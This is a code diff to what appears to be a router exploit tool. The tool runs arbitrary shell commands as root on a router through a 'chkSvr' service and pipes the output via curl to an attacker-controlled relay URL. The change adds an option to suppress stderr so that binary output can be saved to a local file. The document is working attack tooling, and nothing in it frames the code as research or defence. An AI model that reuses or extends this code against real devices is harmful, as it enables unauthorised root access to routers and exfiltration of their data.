@@ -46,6 +46,7 @@ CHK_PORT = __CHK_PORT__
 TIMEOUT = __TIMEOUT__
 COMMAND = __COMMAND__
 TOKEN = __TOKEN__
+COMBINE_STDERR = __COMBINE_STDERR__
 EXPECTED_ROUTER_IP = socket.gethostbyname(ROUTER)
 state_lock = threading.Lock()
 results = {
@@ -57,13 +58,18 @@ results = {
     "put_seen": False,
 }
 
+_CMD_LINE = (
+    "sh -c " + shlex.quote(COMMAND) + ("\n" if COMBINE_STDERR else " 2>/dev/null\n")
+)
+_GROUP_END = "} 2>&1 | " if COMBINE_STDERR else "} | "
 SCRIPT = (
     "PATH=/sbin:/usr/sbin:/bin:/usr/bin; export PATH\n"
     "{\n"
-    "sh -c " + shlex.quote(COMMAND) + "\n"
-    "rc=$?\n"
+    + _CMD_LINE
+    + "rc=$?\n"
     "printf '\\n" + TOKEN + "%d\\n' \"$rc\"\n"
-    "} 2>&1 | curl --silent --show-error -H " + shlex.quote("X-MF289F-Token: " + TOKEN) + " -T- http://__RELAY_URL__/result\n"
+    + _GROUP_END
+    + "curl --silent --show-error -H " + shlex.quote("X-MF289F-Token: " + TOKEN) + " -T- http://__RELAY_URL__/result\n"
 ).encode()
 
 
@@ -310,6 +316,7 @@ def build_remote_runner(args, token):
         "__TIMEOUT__": str(args.timeout),
         "__COMMAND__": json.dumps(args.command),
         "__TOKEN__": json.dumps(token),
+        "__COMBINE_STDERR__": "False" if args.output else "True",
     }
     remote = REMOTE_RUNNER
     for placeholder, value in replacements.items():
@@ -409,7 +416,7 @@ def main():
         formatter_class=argparse.RawDescriptionHelpFormatter,
     )
     parser.add_argument("command", nargs="?", default="id", help="shell command to run as root (default: id)")
-    parser.add_argument("-o", "--output", type=Path, help="write combined command output to this local file")
+    parser.add_argument("-o", "--output", type=Path, help="write binary-safe command stdout to this local file (stderr suppressed)")
     parser.add_argument("--router", default=DEFAULT_ROUTER, help=f"router LAN address (default: {DEFAULT_ROUTER})")
     parser.add_argument("--local-ip", default="", help="local PC LAN IPv4 for callbacks (default: auto-detect)")
     parser.add_argument("--chk-port", type=int, default=DEFAULT_CHK_PORT, help=f"chkSvr TCP port (default: {DEFAULT_CHK_PORT})")
